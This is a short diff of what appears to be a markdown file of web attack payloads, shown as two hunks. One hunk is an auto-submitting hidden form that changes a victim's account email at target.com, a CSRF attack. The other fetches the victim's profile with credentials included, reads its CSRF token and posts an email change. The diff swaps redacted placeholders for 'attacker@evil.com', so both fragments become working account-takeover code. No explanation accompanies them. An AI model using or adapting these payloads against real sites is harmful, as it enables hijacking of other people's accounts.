@@ -17,7 +17,7 @@ setTimeout(() => {
     const form = document.createElement('form');
     form.method = 'POST';
     form.action = 'https://target.com/account/change-email';
-    form.innerHTML = '<input name="email" value="<EMAIL-REDACTED>">';
+    form.innerHTML = '<input name="email" value="attacker@evil.com">';
     document.body.appendChild(form);
     form.submit();
 }, 5000);
@@ -123,7 +123,7 @@ fetch('https://target.com/api/profile', {credentials: 'include'})
               'Content-Type': 'application/json',
               'X-CSRF-Token': data.csrf_token
           },
-          body: JSON.stringify({email: '<EMAIL-REDACTED>'})
+          body: JSON.stringify({email: 'attacker@evil.com'})
       });
   });
 ```
